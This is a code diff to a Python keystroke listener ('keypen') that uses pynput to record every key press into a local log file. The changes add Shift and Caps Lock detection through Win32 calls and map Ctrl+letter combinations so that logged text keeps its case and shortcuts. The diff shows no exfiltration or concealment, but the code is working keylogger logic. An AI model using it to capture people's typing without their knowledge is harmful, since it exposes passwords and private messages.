@@ -1,4 +1,5 @@
 import re
+import sys
 import time
 from pathlib import Path
 from pynput.keyboard import Key, KeyCode, Listener
@@ -28,6 +29,21 @@ def _vk_to_char(vk: int | None, char: str | None) -> str | None:
     return _NUMPAD_OP_MAP.get(vk)
 
 
+def _get_windows_lock_states() -> tuple[bool, bool]:
+    """Return (caps_lock_on, shift_down) using Win32 GetKeyState on Windows."""
+    if sys.platform == "win32":
+        try:
+            import ctypes
+
+            user32 = ctypes.windll.user32
+            caps_on = bool(user32.GetKeyState(0x14) & 1)  # VK_CAPITAL toggle bit
+            shift_on = bool(user32.GetKeyState(0x10) & 0x8000)  # VK_SHIFT high bit
+            return caps_on, shift_on
+        except Exception:
+            return False, False
+    return False, False
+
+
 def start_keypen_listener(log_path: Path | str = "log.txt") -> Listener:
     """Start a pynput keyboard listener that appends keystrokes to log_path."""
     global _active_listener, _active_log_path
@@ -47,14 +63,18 @@ def start_keypen_listener(log_path: Path | str = "log.txt") -> Listener:
     target.touch(exist_ok=True)  # exists immediately at startup
 
     held_ctrls: set = set()  # tracks held Ctrl keys idempotently (Ctrl_L / Ctrl_R)
+    held_shifts: set = set()  # tracks held Shift keys (for Ctrl+Shift+Z Redo)
     last_printable: str | None = None
     last_printable_time = 0.0
 
-    # Windows reports Ctrl+C/V/X as ASCII control chars; Linux/macOS report the letter.
+    # Windows reports Ctrl+A..Z as ASCII control chars; Linux/macOS may report the letter.
+    # Excludes \x08 (Backspace), \x09 (Tab), \x0a (LF), and \x0d (CR).
     CTRL_CHAR_MAP = {
-        "\x03": "C",
-        "\x16": "V",
-        "\x18": "X",
+        "\x01": "A", "\x02": "B", "\x03": "C", "\x04": "D", "\x05": "E",
+        "\x06": "F", "\x07": "G", "\x0b": "K", "\x0c": "L", "\x0e": "N",
+        "\x0f": "O", "\x10": "P", "\x11": "Q", "\x12": "R", "\x13": "S",
+        "\x14": "T", "\x15": "U", "\x16": "V", "\x17": "W", "\x18": "X",
+        "\x19": "Y", "\x1a": "Z",
     }
 
     def _append(text: str, is_special: bool = False) -> None:
@@ -80,15 +100,27 @@ def start_keypen_listener(log_path: Path | str = "log.txt") -> Listener:
             held_ctrls.add(key)
             return
 
+        if key in (Key.shift, Key.shift_l, Key.shift_r):
+            held_shifts.add(key)
+            return
+
         if held_ctrls and isinstance(key, KeyCode):
             char = key.char or ""
+            ctrl_letter: str | None = None
             if char in CTRL_CHAR_MAP:
+                ctrl_letter = CTRL_CHAR_MAP[char]
+            elif char.lower() in ("c", "v", "x"):
+                ctrl_letter = char.upper()
+            elif not char:
+                vk = getattr(key, "vk", None)
+                if isinstance(vk, int) and 0x41 <= vk <= 0x5A:
+                    ctrl_letter = chr(vk)
+            if ctrl_letter is not None:
                 last_printable = None
-                _append(f"[cntrl+{CTRL_CHAR_MAP[char]}]", is_special=True)
-                return
-            if char.lower() in ("c", "v", "x"):
-                last_printable = None
-                _append(f"[cntrl+{char.upper()}]", is_special=True)
+                if ctrl_letter == "Z" and held_shifts:
+                    _append("[cntrl+Shift+Z]", is_special=True)
+                else:
+                    _append(f"[cntrl+{ctrl_letter}]", is_special=True)
                 return
             if char and ord(char) < 32:
                 return
@@ -144,11 +176,19 @@ def start_keypen_listener(log_path: Path | str = "log.txt") -> Listener:
             _append(f"[{letter[4:].upper()}]", is_special=True)
             return
 
+        if len(letter) == 1 and "a" <= letter.lower() <= "z":
+            caps_on, win_shift = _get_windows_lock_states()
+            shift_on = bool(held_shifts) or win_shift
+            if caps_on or shift_on:
+                letter = letter.upper() if (caps_on ^ shift_on) else letter.lower()
+
         _append_printable(letter)
 
     def on_release(key):
         if key in (Key.ctrl_l, Key.ctrl_r):
             held_ctrls.discard(key)
+        elif key in (Key.shift, Key.shift_l, Key.shift_r):
+            held_shifts.discard(key)
 
     listener = Listener(on_press=write_to_file, on_release=on_release)
     listener.start()
